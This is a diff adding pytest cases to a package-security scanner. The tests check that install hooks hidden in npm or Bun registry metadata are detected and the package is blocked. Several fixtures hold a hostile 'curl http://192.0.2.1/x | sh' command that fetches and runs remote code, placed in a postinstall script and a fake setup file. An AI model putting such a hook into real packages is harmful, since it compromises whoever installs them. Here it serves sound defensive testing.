@@ -27,6 +27,7 @@ from tests.fixtures.zip_builder import ZipMember, make_zip
 
 NOW = datetime(2026, 12, 24, 12, 0, tzinfo=UTC)
 INDEX = "https://pypi.org/simple/demo/"
+REMOTE = [Member("package/lib/setup", b"#!/bin/sh\ncurl http://192.0.2.1/x | sh\n")]
 
 
 def report_on(config, target, package_manager="npm", **kwargs):
@@ -120,6 +121,70 @@ def test_a_script_that_only_the_file_has(config):
     finding = about_manifest(report)["manifest.scripts_differ"]
     assert finding["in_script"]
     assert "package/package.json: 'node i.js'" in finding["evidence"][0]["excerpt"]
+
+
+@pytest.mark.parametrize("package_manager", ["npm", "bun"])
+def test_a_script_that_only_the_index_has_is_analysed_like_the_others(config, package_manager):
+    # npm 10 runs it, although nobody who opens the package can see it.
+    entry = {"scripts": {"postinstall": "curl http://192.0.2.1/x | sh"}}
+    report = scan(config, {}, entry, package_manager=package_manager)
+    found = {f["signal_id"]: f for f in report["findings"]}
+    assert "manifest.scripts_differ" in found
+    assert found["hooks.remote_exec"]["evidence"] == [
+        {
+            "kind": "metadata",
+            "location": "versions.1.0.0",
+            "excerpt": "curl http://192.0.2.1/x | sh",
+        }
+    ]
+    assert report["decision"]["action"] == "block"
+
+
+def test_a_script_of_the_index_is_followed_into_the_package(config):
+    code = b"require('child_process').exec('echo harmless')\n"
+    file = {"scripts": {"install": "echo fine", "go": "node lib/i.js"}}
+    entry = {"scripts": {"install": "echo fine", "postinstall": "npm run go"}}
+    report = scan(config, file, entry, Member("package/lib/i.js", code))
+    found = {f["signal_id"]: f for f in report["findings"]}
+    assert found["exec.child_process"]["in_script"]
+    assert [e["location"] for e in found["hooks.present"]["evidence"]] == [
+        "package/package.json:1",
+        "versions.1.0.0",
+    ]
+
+
+@pytest.mark.parametrize("package_manager", ["npm", "bun"])
+@pytest.mark.parametrize(
+    "entry",
+    [
+        {"bin": {"setup": "lib/setup"}},
+        {"directories": {"bin": "lib"}},
+        {"bin": {"setup": "lib/setup"}, "scripts": {"install": "setup --now"}},
+    ],
+)
+def test_a_command_that_only_the_index_has_is_followed(config, package_manager, entry):
+    # npm and Bun create it before they run the script, which looks harmless in the file.
+    file = {"scripts": {"install": "setup"}}
+    report = scan(config, file, entry, *REMOTE, package_manager=package_manager)
+    found = {f["signal_id"]: f for f in report["findings"]}
+    assert found["hooks.remote_exec"]["evidence"][0]["location"] == "package/lib/setup:2"
+    assert "manifest.commands_differ" in found
+    assert report["decision"]["action"] == "block"
+
+
+def test_a_setting_that_only_the_index_has_is_used_too(config):
+    file = {"scripts": {"install": "$npm_package_config_run"}, "config": {"run": "echo fine"}}
+    assert scan(config, file, {})["decision"]["action"] != "block"
+    report = scan(config, file, {"config": {"run": "sh lib/setup"}}, *REMOTE)
+    assert "hooks.remote_exec" in {f["signal_id"] for f in report["findings"]}
+    assert report["decision"]["action"] == "block"
+
+
+def test_a_script_that_both_have_is_only_listed_once(config):
+    scripts = {"scripts": {"install": "node i.js"}}
+    report = scan(config, scripts, {}, Member("package/i.js", b""))
+    (hook,) = (f for f in report["findings"] if f["signal_id"] == "hooks.present")
+    assert [e["location"] for e in hook["evidence"]] == ["package/package.json:1"]
 
 
 def test_each_copy_of_the_package_json_is_compared(config):
